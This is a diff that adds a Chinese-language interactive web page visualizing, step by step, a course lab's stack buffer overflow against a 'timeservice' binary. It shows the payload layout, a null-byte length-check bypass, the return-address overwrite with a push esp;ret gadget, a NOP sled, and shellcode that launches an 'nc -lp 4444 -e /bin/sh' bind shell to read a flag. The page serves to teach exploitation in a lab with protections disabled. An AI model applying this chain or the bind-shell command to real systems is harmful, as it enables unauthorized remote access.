@@ -1,0 +1,318 @@
+<!DOCTYPE html>
+<html lang="zh">
+<head>
+<meta charset="UTF-8">
+<title>ICS Lab3 · 栈变化分步图</title>
+<meta name="claude:search" content="一个像素地牢风格的交互网页，分步演示 ICS Lab3 timeservice 缓冲区溢出攻击中栈的变化：从 payload 布局、绕过 strlen 检查、memcpy 溢出、strftime 陷阱、push esp;ret 跳转、短跳跨过参数槽、NOP 滑板到 shellcode 起 bind shell。可用上一步/下一步按钮逐步查看，右侧结合真实实验数据讲解。也叫栈帧溢出流程图、exploit 可视化。">
+<meta name="viewport" content="width=device-width, initial-scale=1">
+<link rel="preconnect" href="https://fonts.googleapis.com">
+<link rel="preconnect" href="https://fonts.gstatic.com" crossorigin>
+<link href="https://fonts.googleapis.com/css2?family=Press+Start+2P&family=VT323&display=swap" rel="stylesheet">
+<style>
+  :root{
+    --bg:#0e0b16; --panel:#171225; --ink:#e8e2d0; --dim:#8a80a8;
+    --gold:#f2c14e; --green:#8bd450; --red:#e85d75; --blue:#5cc8ff;
+    --purple:#b06be0; --line:#2c2340; --cell:#20192f;
+  }
+  *{box-sizing:border-box}
+  body{
+    margin:0; background:var(--bg); color:var(--ink);
+    font-family:'VT323',monospace; font-size:21px; line-height:1.35;
+    background-image:radial-gradient(circle at 50% -10%,#241a3a 0,#0e0b16 60%);
+    min-height:100vh;
+  }
+  .wrap{max-width:1100px;margin:0 auto;padding:18px 16px 60px}
+  h1{
+    font-family:'Press Start 2P',monospace; color:var(--gold);
+    font-size:17px; line-height:1.6; text-align:center;
+    text-shadow:3px 3px 0 #000; margin:10px 0 4px;
+  }
+  .sub{text-align:center;color:var(--dim);font-size:19px;margin-bottom:16px}
+  .board{
+    display:grid; grid-template-columns:minmax(300px,1fr) minmax(300px,1fr);
+    gap:16px; align-items:start;
+  }
+  @media(max-width:760px){.board{grid-template-columns:1fr}}
+  .panel{
+    background:var(--panel); border:3px solid var(--line);
+    border-radius:4px; padding:12px 14px;
+    box-shadow:0 0 0 3px #000, 6px 6px 0 #000;
+  }
+  .panel h2{
+    font-family:'Press Start 2P',monospace;font-size:11px;color:var(--blue);
+    margin:2px 0 12px; letter-spacing:1px;
+  }
+  /* stack */
+  .stacktitle{display:flex;justify-content:space-between;color:var(--dim);font-size:17px;margin-bottom:6px}
+  .stack{display:flex;flex-direction:column;gap:3px}
+  .cell{
+    position:relative; background:var(--cell); border:2px solid var(--line);
+    border-radius:3px; padding:7px 9px; transition:all .18s;
+    display:flex; justify-content:space-between; align-items:center; gap:8px;
+  }
+  .cell .off{color:var(--dim);font-size:16px;min-width:74px}
+  .cell .lbl{flex:1;text-align:right}
+  .cell.hot{border-color:var(--gold);background:#2d2410;box-shadow:0 0 12px #f2c14e55}
+  .cell.danger{border-color:var(--red);background:#2e1620;box-shadow:0 0 12px #e85d7555}
+  .cell.ok{border-color:var(--green);background:#16260f;box-shadow:0 0 10px #8bd45044}
+  .cell.faint{opacity:.38}
+  .tag{
+    position:absolute; left:-10px; transform:translateX(-100%);
+    font-family:'Press Start 2P',monospace;font-size:9px;
+    padding:3px 6px;border-radius:3px;white-space:nowrap;
+  }
+  .tag.eip{background:var(--red);color:#fff;box-shadow:2px 2px 0 #000}
+  .tag.esp{background:var(--blue);color:#06121c;box-shadow:2px 2px 0 #000}
+  @media(max-width:760px){.tag{position:static;transform:none;display:inline-block;margin-right:6px}}
+  /* explain */
+  .steptag{font-family:'Press Start 2P',monospace;font-size:10px;color:var(--gold);margin-bottom:10px}
+  .explain p{margin:0 0 10px}
+  code,.k{color:var(--green);font-family:'VT323',monospace;font-size:20px}
+  .explain .warn{color:var(--red)}
+  .data{
+    margin-top:10px;border-top:2px dashed var(--line);padding-top:10px;
+    color:var(--dim);font-size:18px;
+  }
+  .data b{color:var(--purple)}
+  .flow{color:var(--blue)}
+  /* controls */
+  .ctrl{display:flex;justify-content:center;align-items:center;gap:12px;margin:18px 0 6px}
+  button{
+    font-family:'Press Start 2P',monospace;font-size:10px;cursor:pointer;
+    background:var(--panel);color:var(--ink);border:3px solid var(--line);
+    padding:11px 14px;border-radius:4px;box-shadow:3px 3px 0 #000;
+  }
+  button:hover:not(:disabled){border-color:var(--gold);color:var(--gold)}
+  button:active:not(:disabled){transform:translate(2px,2px);box-shadow:1px 1px 0 #000}
+  button:disabled{opacity:.35;cursor:default}
+  .count{font-family:'Press Start 2P',monospace;font-size:10px;color:var(--dim);min-width:60px;text-align:center}
+  .dots{display:flex;justify-content:center;gap:6px;flex-wrap:wrap;margin-top:8px}
+  .dot{width:11px;height:11px;border-radius:2px;background:var(--line);cursor:pointer}
+  .dot.on{background:var(--gold)}
+  .foot{text-align:center;color:var(--dim);font-size:16px;margin-top:22px}
+  .legend{display:flex;gap:14px;justify-content:center;flex-wrap:wrap;color:var(--dim);font-size:16px;margin-top:10px}
+  .sw{display:inline-block;width:12px;height:12px;border-radius:2px;vertical-align:-1px;margin-right:4px}
+</style>
+</head>
+<body>
+<div class="wrap">
+  <h1>timeservice 栈溢出 · 分步栈图</h1>
+  <div class="sub">ICS Lab3 · 用你实测的数据，一步步看栈怎么被改、控制流怎么被劫持</div>
+
+  <div class="board">
+    <div class="panel">
+      <div class="stacktitle"><span>低地址 / payload 开头 ↑</span><span>→ 高地址 / 返回地址 ↓</span></div>
+      <div class="stack" id="stack"></div>
+      <div class="legend">
+        <span><span class="sw" style="background:var(--gold)"></span>正在动</span>
+        <span><span class="sw" style="background:var(--red)"></span>出问题/被劫持</span>
+        <span><span class="sw" style="background:var(--green)"></span>成功</span>
+      </div>
+    </div>
+
+    <div class="panel explain">
+      <div class="steptag" id="steptag"></div>
+      <h2 id="stepttl"></h2>
+      <div id="stepbody"></div>
+    </div>
+  </div>
+
+  <div class="ctrl">
+    <button id="prev">◀ 上一步</button>
+    <span class="count" id="count"></span>
+    <button id="next">下一步 ▶</button>
+  </div>
+  <div class="dots" id="dots"></div>
+
+  <!-- 原理 + 知识点 -->
+  <div class="panel" style="margin-top:24px">
+    <h2>▍一句话原理</h2>
+    <p style="margin:0 0 6px">服务检查长度用 <span class="k">strlen</span>，拷贝却用 <span class="k">memcpy</span> 按实际字节数拷进只有 128 字节的栈缓冲区。我们用首字节 <code>\0</code> 骗过长度检查，再发超长数据把栈上的<b style="color:var(--purple)">返回地址</b>改成一条 <span class="k">push esp;ret</span> gadget——函数返回时不回原处，而是跳到栈上我们布好的 shellcode，起一个 bind shell，连上去读 flag。</p>
+    <p style="margin:0;color:var(--dim);font-size:18px">核心就一句：<span class="flow">把"函数该回哪"这个地址，改成"执行我的代码"。</span></p>
+  </div>
+
+  <div class="panel" style="margin-top:16px">
+    <h2>▍必懂知识点（答辩会问）</h2>
+    <div id="kp"></div>
+  </div>
+
+  <div class="foot">数据来自 Felicia 在个人实例（端口 1360 / 实例 27）上的真实实测 · OFFSET=144 · gadget 0xf7dab095 · 可写地址 0x804b800</div>
+</div>
+
+<script>
+// 栈/payload 单元（顶=payload开头=低地址，底=返回地址区=高地址）
+const cells = [
+  {id:'c0', off:'[0]',        lbl:'\\x00  首字节'},
+  {id:'c1', off:'[1..143]',   lbl:'填充 ×143 (0x41 "A")'},
+  {id:'c2', off:'[144..147]', lbl:'返回地址 → 0xf7dab095'},
+  {id:'c3', off:'[148..149]', lbl:'eb 06  短跳'},
+  {id:'c4', off:'[150..151]', lbl:'填充 ×2'},
+  {id:'c5', off:'[152..155]', lbl:'0x804b800  strftime 可写地址'},
+  {id:'c6', off:'[156..171]', lbl:'NOP 滑板 (0x90 ×16)'},
+  {id:'c7', off:'[172..]',    lbl:'shellcode (70B) → nc -lp 4444'},
+];
+
+const steps = [
+  {
+    tag:'STEP 0 / 10', ttl:'正常时的栈帧',
+    body:`<p>get_time 里有个固定 <span class="k">128 字节</span>的栈缓冲区 <code>timebuf</code>。它上面依次是保存的寄存器、strftime 要用的参数、以及函数的<b>返回地址</b>。</p>
+      <p>正常请求时数据老实待在 timebuf 里，函数处理完按返回地址回去，一切正常。</p>
+      <div class="data"><b>漏洞根源：</b>服务先用 <code>strlen</code> 查长度，却用 <code>memcpy</code> 按<b>实际收到的字节数</b>拷进只有 128 字节的 timebuf —— 长度对不上，就能溢出。</div>`,
+    hot:[], cls:{}, eip:null, esp:null, faintAll:true
+  },
+  {
+    tag:'STEP 1 / 10', ttl:'构造 payload 布局',
+    body:`<p>按实测偏移把这一包拼出来（右边栈图就是它）：</p>
+      <p><code>\\0</code> + 143 填充 + <span class="k">返回地址</span> + 短跳 + 填充 + <span class="k">可写地址</span> + NOP 滑板 + shellcode。</p>
+      <div class="data"><b>关键偏移：</b>返回地址在 <b>偏移 144</b>，strftime 指针槽在 <b>偏移 152</b>，都是用 cyclic 模式在 gdb 里量出来的。</div>`,
+    hot:['c0','c1','c2','c3','c4','c5','c6','c7'], cls:{}, eip:null, esp:null
+  },
+  {
+    tag:'STEP 2 / 10', ttl:'首字节 \\0 骗过长度检查',
+    body:`<p>payload 第一个字节是 <code>\\x00</code>。服务拿它去 <code>strlen</code>，遇到 \\0 立刻停 → <span class="k">长度 = 0</span>，轻松过检查。</p>
+      <p>因为是 UDP + memcpy 按实际长度拷，中间的 \\0 完全不影响后面的字节。</p>
+      <div class="data">只有<b>这一个</b>首字节 \\0 是用来骗 strlen 的。</div>`,
+    hot:['c0'], cls:{c0:'hot'}, eip:null, esp:null
+  },
+  {
+    tag:'STEP 3 / 10', ttl:'memcpy 溢出，覆盖一切',
+    body:`<p>检查过了，<code>memcpy</code> 按真实收到的长度把整包拷进 128 字节的 timebuf。</p>
+      <p class="warn">→ 溢出！填充一路盖过保存寄存器、strftime 参数槽、直到<b>返回地址</b>。</p>
+      <div class="data">到返回地址正好是 <b>144 字节</b>（含前导 \\0）——这就是 OFFSET。</div>`,
+    hot:['c0','c1','c2'], cls:{c1:'danger',c2:'danger'}, eip:null, esp:null
+  },
+  {
+    tag:'STEP 4 / 10', ttl:'strftime 陷阱：先填好可写地址',
+    body:`<p>在 <code>ret</code> <b>之前</b>，get_time 会调 <code>strftime</code> 把时间写进一个输出缓冲区——而那个输出指针就在<b>偏移 152</b>，已经被我们盖掉了。</p>
+      <p class="warn">若这里是 "A"（0x41414141），strftime 往非法地址写就会先崩在 libc（<code>mov [esi],0</code>）。</p>
+      <p>所以我们在 152 填一个合法可写地址 <span class="k">0x804b800</span>（二进制 rw 段中间），strftime 正常写、不崩，程序才能走到 ret。</p>
+      <div class="data"><b>esi = 0x804b800</b>（而不是 0x41414141）→ 越过陷阱。</div>`,
+    hot:['c5'], cls:{c5:'ok'}, eip:null, esp:null
+  },
+  {
+    tag:'STEP 5 / 10', ttl:'ret：弹出我们的地址',
+    body:`<p>get_time 执行 <code>ret</code>，从偏移 144 弹出 4 字节到 <span class="k">EIP</span>——那是我们放的 <b>0xf7dab095</b>。</p>
+      <p>这台机器 libc 里<b>没有</b> <code>jmp esp</code>，所以改用等效的 <code>push esp; ret</code> 这条 gadget（在 iconv_close+5）。</p>
+      <div class="data">ret 之后 <b class="flow">ESP 指向偏移 148</b>（返回地址正上方）。</div>`,
+    hot:['c2'], cls:{c2:'hot'}, eip:'c2', esp:'c3'
+  },
+  {
+    tag:'STEP 6 / 10', ttl:'push esp; ret → 跳到栈顶',
+    body:`<p>EIP 现在执行 gadget：<code>push esp</code> 把当前 ESP（指向偏移 148）压栈，<code>ret</code> 再把它弹进 EIP。</p>
+      <p class="flow">→ EIP = 偏移 148 的地址。控制流跳回栈上、跳到我们的数据里！</p>
+      <div class="data">妙处：它跳的是<b>当前栈顶</b>，不依赖任何写死的栈绝对地址 → 本地量到的，远程一发命中。</div>`,
+    hot:['c3'], cls:{c3:'hot'}, eip:'c3', esp:'c3'
+  },
+  {
+    tag:'STEP 7 / 10', ttl:'短跳 eb 06：跨过地址槽',
+    body:`<p>偏移 148 放的是 <code>eb 06</code>（短跳 +6）。</p>
+      <p>为什么要跳？因为紧跟着的偏移 152 是 strftime 用的那个地址 <code>0x804b800</code>，当成指令执行会乱套。短跳正好<b>跨过它</b>，落到偏移 156。</p>
+      <div class="data">148 → (跳过 150、152 的地址槽) → <b class="flow">落到 156</b> 的 NOP 滑板。</div>`,
+    hot:['c3','c5','c6'], cls:{c3:'hot',c5:'faint',c6:'ok'}, eip:'c6', esp:'c3'
+  },
+  {
+    tag:'STEP 8 / 10', ttl:'NOP 滑板',
+    body:`<p>偏移 156 起是一串 <code>0x90</code>（NOP，什么都不做、往下一条走）。</p>
+      <p>作用是<b>容错</b>：就算落点有几字节偏差，只要落在这片 NOP 里，CPU 就一路"滑"到真正的 shellcode。</p>
+      <div class="data">像一段缓冲跑道，让远程的细微栈偏移也能稳稳命中。</div>`,
+    hot:['c6'], cls:{c6:'ok'}, eip:'c6', esp:'c3'
+  },
+  {
+    tag:'STEP 9 / 10', ttl:'shellcode：起 bind shell',
+    body:`<p>滑到偏移 172 的 shellcode，执行你写的 70 字节机器码：</p>
+      <p><code>execve("/bin/sh", ["/bin/sh","-c","nc -lp 4444 -e /bin/sh"], NULL)</code></p>
+      <p>于是目标机 Time 上起了一个监听 4444、绑着 shell 的 nc。</p>
+      <div class="data">shellcode 全程无 \\0；用 call/pop 取命令串、push 构造字符串，objdump 核对过没有 00 字节。</div>`,
+    hot:['c7'], cls:{c7:'ok'}, eip:'c7', esp:'c3'
+  },
+  {
+    tag:'STEP 10 / 10', ttl:'连上去，拿 flag',
+    body:`<p>从 Chuck 连目标机刚起的 bind shell：</p>
+      <p><code>nc time 4444</code> → 得到一个以 time 用户身份运行的 shell。</p>
+      <p class="k">cat /home/time/flag.txt → flag 到手 🏁</p>
+      <div class="data"><b>整条链：</b><span class="flow">\\0 骗检查 → memcpy 溢出 → 填 strftime 可写地址越过陷阱 → ret 到 push esp;ret → 跳栈顶 → 短跳 → NOP 滑板 → shellcode → bind shell → 读 flag</span></div>`,
+    hot:['c7'], cls:{c7:'ok'}, eip:null, esp:null
+  },
+];
+
+// knowledge points
+const kps = [
+  ['栈 & 栈帧', '函数调用时栈上放：局部变量、保存的寄存器、<b>返回地址</b>。栈从高地址往低地址长，但局部缓冲区溢出是往高地址写，正好能盖到返回地址。'],
+  ['返回地址劫持', 'ret 指令做的事就是"弹出栈顶 4 字节放进 EIP"。只要把返回地址那 4 字节换成我们要的地址，CPU 就乖乖跳过去——这是整个攻击的命门。'],
+  ['为什么能溢出', 'strlen 遇 \\0 停、memcpy 按收到的真实长度拷，两者长度不一致 → 越界写。128 字节的 timebuf 收了 240+ 字节，多出来的全盖到了上面。'],
+  ['\\0 绕过长度检查', '首字节放 \\x00 → strlen=0 过检查；UDP+memcpy 不受中间 \\0 影响，照样把整包拷进去。'],
+  ['OFFSET（偏移）怎么量', '发一段 De Bruijn cyclic 序列（每 4 字节都唯一），崩溃后看 EIP/寄存器里是哪 4 字节，反查它在序列里的位置 = 到返回地址的距离。实测 144。'],
+  ['push esp;ret（替代 jmp esp）', '本机 libc 没有 jmp esp。push esp;ret 效果一样：跳到"当前栈顶"。好处是不依赖写死的栈绝对地址 → 本地量到的 gadget 远程直接命中（ASLR 关、环境一致）。'],
+  ['strftime 陷阱', 'get_time 在 ret 之前会对一个输出指针调 strftime。那个指针也在溢出范围里，若填成 "AAAA" 会先崩在 libc。必须填合法可写地址 0x804b800 才能顺利走到 ret。'],
+  ['短跳 eb 06', '跳过数据区里那个 4 字节地址槽（0x804b800），它当指令执行会乱套，短跳正好跨过它落到 NOP 滑板。'],
+  ['NOP 滑板', '一串 0x90（空操作）。容错用：落点有偏差也能"滑"到真正的 shellcode。'],
+  ['shellcode & bind shell', '手写的机器码，必须无 \\0（否则被当字符串结尾截断）。做 execve 起 nc -lp 4444 -e /bin/sh，等我们从 Chuck 连上。用 call/pop、push 构造字符串避开 null。'],
+  ['两层 fork & gdb', '服务 main→listener→每请求子进程，所以 gdb 要 set follow-fork-mode child；每次重跑前 pkill -9 -f timeservice，否则残留进程占着 UDP 2222 导致 bind 失败。'],
+  ['保护为何全关', 'Makefile 的 -fno-stack-protector(无 canary) / -z execstack(栈可执行) / -no-pie(地址固定) / norelro + ASLR 关，四样齐全，栈溢出才能这么直接地打通。'],
+];
+const kpEl=document.getElementById('kp');
+kps.forEach(([t,d])=>{
+  const row=document.createElement('div');
+  row.style.cssText='border-left:3px solid var(--line);padding:4px 0 10px 12px;margin-bottom:8px';
+  row.innerHTML=`<div style="font-family:'Press Start 2P',monospace;font-size:10px;color:var(--gold);margin-bottom:5px">${t}</div><div style="color:var(--dim);font-size:18px;line-height:1.35">${d}</div>`;
+  kpEl.appendChild(row);
+});
+
+// build stack
+const stackEl = document.getElementById('stack');
+cells.forEach(c=>{
+  const d=document.createElement('div');
+  d.className='cell'; d.id=c.id;
+  d.innerHTML=`<span class="off">${c.off}</span><span class="lbl">${c.lbl}</span>`;
+  stackEl.appendChild(d);
+});
+
+let i = 0;
+const dotsEl=document.getElementById('dots');
+steps.forEach((s,idx)=>{
+  const dot=document.createElement('div');
+  dot.className='dot'; dot.onclick=()=>{i=idx;render()};
+  dotsEl.appendChild(dot);
+});
+
+function render(){
+  const s=steps[i];
+  document.getElementById('steptag').textContent=s.tag;
+  document.getElementById('stepttl').textContent=s.ttl;
+  document.getElementById('stepbody').innerHTML=s.body;
+  // cells
+  cells.forEach(c=>{
+    const el=document.getElementById(c.id);
+    el.className='cell';
+    if(s.faintAll) el.classList.add('faint');
+    if(s.cls && s.cls[c.id]) el.classList.add(s.cls[c.id]);
+    else if(s.hot && s.hot.includes(c.id) && !s.faintAll) {/* highlighted via cls only */}
+    // clear old tags
+    el.querySelectorAll('.tag').forEach(t=>t.remove());
+  });
+  // eip/esp tags
+  function addTag(cellId,cls,txt){
+    if(!cellId) return;
+    const el=document.getElementById(cellId);
+    const t=document.createElement('span');
+    t.className='tag '+cls; t.textContent=txt;
+    el.appendChild(t);
+  }
+  addTag(s.esp,'esp','ESP');
+  addTag(s.eip,'eip','EIP');
+  // controls
+  document.getElementById('prev').disabled = i===0;
+  document.getElementById('next').disabled = i===steps.length-1;
+  document.getElementById('count').textContent=(i+1)+' / '+steps.length;
+  [...dotsEl.children].forEach((d,idx)=>d.classList.toggle('on',idx===i));
+}
+document.getElementById('prev').onclick=()=>{if(i>0){i--;render()}};
+document.getElementById('next').onclick=()=>{if(i<steps.length-1){i++;render()}};
+addEventListener('keydown',e=>{
+  if(e.key==='ArrowLeft'&&i>0){i--;render()}
+  if(e.key==='ArrowRight'&&i<steps.length-1){i++;render()}
+});
+render();
+</script>
+</body>
+</html>
